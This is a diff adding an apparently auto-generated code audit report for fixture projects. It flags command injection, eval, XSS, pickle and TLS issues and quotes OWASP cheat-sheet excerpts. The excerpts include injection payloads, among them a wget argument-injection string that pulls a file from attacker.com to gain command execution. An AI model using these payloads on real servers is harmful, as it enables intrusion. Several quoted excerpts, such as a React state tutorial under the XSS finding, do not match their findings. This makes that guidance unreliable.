@@ -1,0 +1,453 @@
+# Code Audit Report
+> Path: [CWD]
+> Files scanned: 3 | Issues: 10 | Unique types: 10
+> Categories: all
+
+---
+## [CRITICAL] os.system() call — command injection risk
+**Category:** python | **Severity:** critical | **Count:** 1
+**Problem:** `os.system()` passes commands to the shell. User-controlled input in the command string enables arbitrary command execution.
+**Fix:** Replace with `subprocess.run([...], check=True)` using a list of arguments. This avoids shell interpretation and command injection.
+**Files:**
+  - `rust/fixtures/projects/py-app/main.py:8`
+**Live best practice (official docs):**
+
+_Source: https://cheatsheetseries.owasp.org/cheatsheets/OS_Command_Injection_Defense_Cheat_Sheet.html (fetched live)_
+
+## Introduction¶
+
+
+Command injection (or OS Command Injection) is a type of injection where software that constructs a system command using externally influenced input does not correctly neutralize the input from special elements that can modify the initially intended command.
+
+
+For example, if the supplied value is:
+
+```
+calc
+```
+
+when typed in a Windows command prompt, the application *Calculator* is displayed.
+
+
+However, if the supplied value has been tampered with, and now it is:
+
+```
+calc & echo "test"
+```
+
+when executed, it changes the meaning of the initial intended value.
+
+
+Now, both the *Calculator* application and the value *test* are displayed:
+
+
+The problem is exacerbated if the compromised process does not follow the principle of least privileges and attacker-controlled commands end up running with special system privileges that increase the amount of damage.
+
+
+
+---
+## Argument Injection¶
+
+
+Every OS Command Injection is also an Argument Injection. In this type of attacks, user input can be passed as arguments while executing a specific command.
+
+
+For example, if the user input is passed through an escape function to escape certain characters like `&`, `|`, `;`, etc.
+
+```
+system("curl " . escape($url));
+```
+
+which will prevent an attacker to run other commands.
+
+
+However, if the attacker controlled string contains an additional argument of the `curl` command:
+
+```
+system("curl " . escape("--help"))
+```
+
+Now when the above code is executed, it will show the output of `curl --help`.
+
+
+Depending upon the system command used, the impact of an Argument injection attack can range from **Information Disclosure** to critical **Remote Code Execution**.
+
+
+
+---
+## Defense option 2: Escape values added to OS commands specific to each OS¶
+
+
+For examples, see [escapeshellarg()](https://www.php.net/manual/en/function.escapeshellarg.php) in PHP.
+
+
+The `escapeshellarg()` surrounds the user input in single quotes, so if the malformed user input is something like `& echo "hello"`, the final output will be like `calc '& echo "hello"'` which will be parsed as a single argument to the command `calc`.
+
+
+Even though `escapeshellarg()` prevents OS Command Injection, an attacker can still pass a single argument to the command.
+
+
+
+---
+## References¶
+
+
+- [SEI CERT C: Do not call system()](https://cmu-sei.github.io/secure-coding-standards/sei-cert-c-coding-standard/rules/environment-env/env33-c/)
+
+- [CWE-77: Command Injection](https://cwe.mitre.org/data/definitions/77.html)
+
+---## [CRITICAL] Command injection — shell exec with dynamic input
+**Category:** security | **Severity:** critical | **Count:** 1
+**Problem:** Passing user-controlled data to shell execution functions enables attackers to run arbitrary OS commands (Remote Code Execution).
+**Fix:** Never pass user input to shell execution. Use child_process.execFile with an argument array. Validate and allowlist all inputs.
+**Files:**
+  - `rust/fixtures/projects/ts-app/src/page.tsx:4`
+**Live best practice (official docs):**
+
+_Source: https://cheatsheetseries.owasp.org/cheatsheets/Nodejs_Security_Cheat_Sheet.html (fetched live)_
+
+## Usage¶
+
+```
+node --permission [--allow-<type>=...] app.js
+```
+
+
+---
+## Examples¶
+
+
+Use only `--permission` to restrict all permissions by default:
+
+```
+node --permission index.js
+```
+
+Use `--allow‑fs‑read` to specify which files or directories Node.js is allowed to read. This is especially useful to prevent Local File Inclusion (LFI) vulnerabilities:
+
+```
+node --permission --allow-fs-read=/uploads/ index.js
+```
+
+Use `--allow-fs-write` to specify where Node.js is allowed to write files:
+
+```
+node --permission --allow-fs-write=/uploads/ index.js
+```
+
+Unauthorized access triggers a runtime error:
+
+```
+Error: Access to this API has been restricted
+code: 'ERR_ACCESS_DENIED'
+permission: 'FileSystemRead'
+resource: '/path/to/file'
+```
+
+Other flags:
+
+
+- `--allow-child-process` — allows using `child_process` APIs
+
+- `--allow-worker` — allows usage of `worker_threads` APIs
+
+- `--allow-addons` — enables loading native addons
+
+- `--allow-wasi` — enables usage of WASI modules
+
+
+**Important note:** Symbolic links are followed even if they point outside the allowed paths. This means that relative symlinks can bypass restrictions and grant unintended access. To stay secure make sure no allowed paths include relative symbolic links when using the permission model.
+
+
+For more details refer to the [official documentation](https://nodejs.org/api/permissions.html).
+
+
+
+---
+## Adhere to general application security principles¶
+
+
+This list mainly focuses on issues that are common in Node.js applications, with recommendations and examples. In addition to these, there are general [security by design principles](https://wiki.owasp.org/index.php/Security_by_Design_Principles) that apply to web applications regardless of technologies used in application server. You should also keep those principles in mind while developing your applications. You can always refer to [OWASP Cheat Sheet Series](https://cheatsheetseries.owasp.org/) to learn more about web application vulnerabilities and mitigation techniques used against them.
+
+
+
+---
+## References¶
+
+
+- [Node.js Security Best Practices](https://nodejs.org/learn/getting-started/security-best-practices)
+
+- [Node.js Permissions](https://nodejs.org/api/permissions.html)
+
+- [Express: Production Security Best Practices](https://expressjs.com/en/advanced/best-practice-security/)
+
+---## [CRITICAL] Dynamic code execution — RCE risk
+**Category:** security | **Severity:** critical | **Count:** 1
+**Problem:** The dynamic code execution function runs arbitrary strings as code. User input reaching it is Remote Code Execution.
+**Fix:** Remove all dynamic code execution. Use JSON.parse() for data parsing. Redesign to avoid runtime code evaluation.
+**Files:**
+  - `rust/fixtures/projects/ts-app/src/page.tsx:6`
+**Live best practice (official docs):**
+
+_Source: https://cheatsheetseries.owasp.org/cheatsheets/OS_Command_Injection_Defense_Cheat_Sheet.html (fetched live)_
+
+## Layer 1¶
+
+
+**Parameterization:** If available, use structured mechanisms that automatically enforce the separation between data and command. These mechanisms can help provide the relevant quoting and encoding.
+
+
+
+---
+## PHP¶
+
+
+PHP exposes two helper functions when you must pass user input to a shell: `escapeshellarg()` and `escapeshellcmd()`.
+
+
+`escapeshellarg()`: Ensures the user can pass only one parameter to the command, cannot add extra parameters, and cannot execute a different command.
+
+
+`escapeshellcmd()`: Ensures the user can execute only the intended command, can pass unlimited parameters, but cannot execute other commands.
+
+
+It is always preferable to use `escapeshellarg()` rather than `escapeshellcmd()` when dealing with user input.
+
+
+For example, consider this code using `wget` with `escapeshellcmd()`:
+
+```
+$url = $_GET['url'];
+$command = 'wget --directory-prefix=..\temp ' . $url;
+system(escapeshellcmd($command));
+```
+
+If the user provides:
+
+```
+http://victim.com/download.php?url=--directory-prefix=. http://attacker.com/malicious.php
+```
+
+`escapeshellcmd()` will still allow this extra parameter meaning the attacker can override the original `--directory-prefix` option, save the file in the current directory and then achieve remote command execution on the server.
+
+
+The safe approach is to use `escapeshellarg()` so that the URL is treated as a single argument:
+
+```
+$url = $_GET['url'];
+$command = 'wget --directory-prefix=..\temp ' . escapeshellarg($url);
+system($command);
+```
+
+Now the malicious input becomes:
+
+```
+wget --directory-prefix=..\temp '--directory-prefix=. http://attacker.com/malicious.php'
+```
+
+Here, the second `--directory-prefix` is part of the quoted string, not a real option, so the attack fails.
+
+
+In addition, it is good security practice to follow these recommendations:
+
+
+- **Hardcode the command**: never allow the user to choose which executable to run.
+
+- **Hardcode options**: required flags (e.g., `--directory-prefix`) should be in the code, not in user input.
+
+- **Validate and restrict input as much as possible**: apply strict validation rules, whitelists, and format checks to minimize the attack surface.
+
+
+
+---## [CRITICAL] Unsafe HTML injection without sanitization — XSS risk
+**Category:** security | **Severity:** critical | **Count:** 1
+**Problem:** Injecting raw HTML strings enables Cross-Site Scripting (XSS). Any user-controlled value can execute arbitrary scripts.
+**Fix:** Always sanitize with DOMPurify before injecting HTML. Import DOMPurify and call sanitize() on the value.
+**Files:**
+  - `rust/fixtures/projects/ts-app/src/page.tsx:10`
+**Live best practice (official docs):**
+
+_Source: https://react.dev/learn.md (fetched live)_
+
+## Updating the screen
+
+Often, you'll want your component to "remember" some information and display it. For example, maybe you want to count the number of times a button is clicked. To do this, add *state* to your component.
+
+First, import [`useState`](/reference/react/useState) from React:
+
+```js
+import { useState } from 'react';
+```
+
+Now you can declare a *state variable* inside your component:
+
+```js
+function MyButton() {
+  const [count, setCount] = useState(0);
+  // ...
+```
+
+You’ll get two things from `useState`: the current state (`count`), and the function that lets you update it (`setCount`). You can give them any names, but the convention is to write `[something, setSomething]`.
+
+The first time the button is displayed, `count` will be `0` because you passed `0` to `useState()`. When you want to change state, call `setCount()` and pass the new value to it. Clicking this button will increment the counter:
+
+```js {5}
+function MyButton() {
+  const [count, setCount] = useState(0);
+
+  function handleClick() {
+    setCount(count + 1);
+  }
+
+  return (
+    <button onClick={handleClick}>
+      Clicked {count} times
+    </button>
+  );
+}
+```
+
+Calling `setCount` tells React to call your component function again. This is called a *re-render*. This time, `count` will be `1`. Then it will be `2`. And so on.
+
+If you render the same component multiple times, each will get its own state. Click each button separately:
+
+<Sandpack>
+
+```js
+import { useState } from 'react';
+
+export default function MyApp() {
+  return (
+    <div>
+      <h1>Counters that update separately</h1>
+      <MyButton />
+      <MyButton />
+    </div>
+  );
+}
+
+function MyButton() {
+  const [count, setCount] = useState(0);
+
+  function handleClick() {
+    setCount(count + 1);
+  }
+
+  return (
+    <button onClick={handleClick}>
+      Clicked {count} times
+    </button>
+  );
+}
+```
+
+```css
+button {
+  display: block;
+  margin-bottom: 5px;
+}
+```
+
+</Sandpack>
+
+Notice how each button "remembers" its own `count` state and doesn't affect other buttons.
+
+
+---
+## Next Steps
+
+By now, you know the basics of how to write React code!
+
+Check out the [Tutorial](/learn/tutorial-tic-tac-toe) to put them into practice and build your first mini-app with React.
+
+---
+
+
+---## [HIGH] pickle.loads() from untrusted source
+**Category:** python | **Severity:** high | **Count:** 1
+**Problem:** Pickle deserialization executes arbitrary Python code. Loading pickled data from an untrusted source (user input, network, database without integrity check) allows remote code execution.
+**Fix:** Never unpickle data from untrusted sources. Use JSON, MessagePack, or Protocol Buffers for data exchange. If pickle is required, verify an HMAC signature before deserializing.
+**Files:**
+  - `rust/fixtures/projects/py-app/main.py:7`
+**Live best practice (official docs):**
+
+_Source: https://cheatsheetseries.owasp.org/cheatsheets/OS_Command_Injection_Defense_Cheat_Sheet.html (fetched live)_
+
+## Layer 1¶
+
+
+**Parameterization:** If available, use structured mechanisms that automatically enforce the separation between data and command. These mechanisms can help provide the relevant quoting and encoding.
+
+
+
+---
+## .NET¶
+
+
+- If starting a process is necessary, use a fixed, fully qualified executable path in `FileName` and set [`UseShellExecute = false`](https://learn.microsoft.com/en-us/dotnet/api/system.diagnostics.processstartinfo.useshellexecute#remarks). This starts the executable directly; it does not validate its arguments.
+
+- On modern .NET, add each argument separately with [`ProcessStartInfo.ArgumentList`](https://learn.microsoft.com/en-us/dotnet/api/system.diagnostics.processstartinfo.argumentlist#remarks). It handles escaping, but untrusted input remains a security risk. Validate each value against the called program's allowed options and operands, such as permitted paths or destinations.
+
+- Do not pass untrusted input to command interpreters such as `cmd.exe`, `powershell.exe`, or `sh -c`.
+
+- .NET Framework has no `ArgumentList`. Avoid constructing `Arguments` from untrusted input; if necessary, restrict values to a command-specific allowlist that needs no quoting. [`Arguments` parsing](https://learn.microsoft.com/en-us/dotnet/api/system.diagnostics.processstartinfo.arguments#remarks) depends on the target program and platform.
+
+
+
+---## [HIGH] requests with verify=False — TLS validation disabled
+**Category:** python | **Severity:** high | **Count:** 1
+**Problem:** Setting `verify=False` disables TLS certificate verification, making the connection vulnerable to man-in-the-middle attacks. An attacker can intercept and modify traffic.
+**Fix:** Remove `verify=False`. If using a self-signed certificate, pass the CA bundle path: `verify='/path/to/ca-bundle.crt'`.
+**Files:**
+  - `rust/fixtures/projects/py-app/main.py:9`
+**Live best practice (official docs):**
+
+_Source: https://cheatsheetseries.owasp.org/cheatsheets/Injection_Prevention_Cheat_Sheet.html (fetched live)_
+
+## Forms of Injection¶
+
+
+Use the guidance for the query language or interpreter your application uses:
+
+
+| Type | When | Reference |
+| --- | --- | --- |
+| SQL injection | Builds SQL queries | [SQL Injection Prevention](SQL_Injection_Prevention_Cheat_Sheet.html) and [Query Parameterization](Query_Parameterization_Cheat_Sheet.html) |
+| Object-relational mapper query injection | Builds query strings with tools such as Hibernate, JPA, LINQ, etc. | [SQL Injection Prevention](SQL_Injection_Prevention_Cheat_Sheet.html) and [Query Parameterization](Query_Parameterization_Cheat_Sheet.html) |
+| NoSQL injection | Builds queries for a NoSQL database | [NoSQL Security](NoSQL_Security_Cheat_Sheet.html) |
+| Cross-site scripting (XSS) | Places untrusted data into browser content | [Cross Site Scripting Prevention](Cross_Site_Scripting_Prevention_Cheat_Sheet.html), [DOM based XSS Prevention](DOM_based_XSS_Prevention_Cheat_Sheet.html) and [XSS Filter Evasion](XSS_Filter_Evasion_Cheat_Sheet.html) |
+| LDAP injection | Builds LDAP queries | [LDAP Injection Prevention](LDAP_Injection_Prevention_Cheat_Sheet.html) |
+| XPath injection | Builds XPath queries | [XPath Injection Prevention](XPath_Injection_Prevention_Cheat_Sheet.html) |
+| OS command injection | Invokes operating system commands | [OS Command Injection Defense](OS_Command_Injection_Defense_Cheat_Sheet.html) |
+| Argument injection | Passes untrusted input as command arguments | [Argument Injection](OS_Command_Injection_Defense_Cheat_Sheet.html#argument-injection) |
+
+
+For Java-specific guidance, see [Injection Prevention in Java](Injection_Prevention_in_Java_Cheat_Sheet.html).
+
+
+
+---## [HIGH] Image missing width/height — causes CLS
+**Category:** layout | **Severity:** high | **Count:** 1
+**Problem:** Images without explicit width and height cause Cumulative Layout Shift (CLS) — a Core Web Vital that affects search ranking.
+**Fix:** Add explicit width and height props, or use fill with a sized wrapper. In Next.js always use next/image.
+**Files:**
+  - `rust/fixtures/projects/ts-app/src/page.tsx:9`
+---## [MEDIUM] print() in production code
+**Category:** python | **Severity:** medium | **Count:** 1
+**Problem:** `print()` writes to stdout with no log level, no timestamps, and no filtering. In production this pollutes logs and can expose sensitive data.
+**Fix:** Replace with `logging.debug()`, `logging.info()`, etc. Configure the root logger at application startup with a structured formatter.
+**Files:**
+  - `rust/fixtures/projects/py-app/main.py:6`
+---## [MEDIUM] Page without metadata export — missing SEO
+**Category:** nextjs | **Severity:** medium | **Count:** 1
+**Problem:** Pages without an exported metadata object or generateMetadata function have no title or description, harming SEO and social sharing.
+**Fix:** Add `export const metadata: Metadata = { title: '...', description: '...' }` to every page.tsx.
+**Files:**
+  - `rust/fixtures/projects/ts-app/src/page.tsx:3`
+---## [MEDIUM] console.log in production code
+**Category:** node | **Severity:** medium | **Count:** 1
+**Problem:** console.log statements leak internal data structures, variable values, and potential secrets to server logs and browser consoles.
+**Fix:** Remove console.log before deploying. Use a structured logger (pino, winston) with log levels for intentional server-side logging.
+**Files:**
+  - `rust/fixtures/projects/ts-app/src/page.tsx:5`
+---
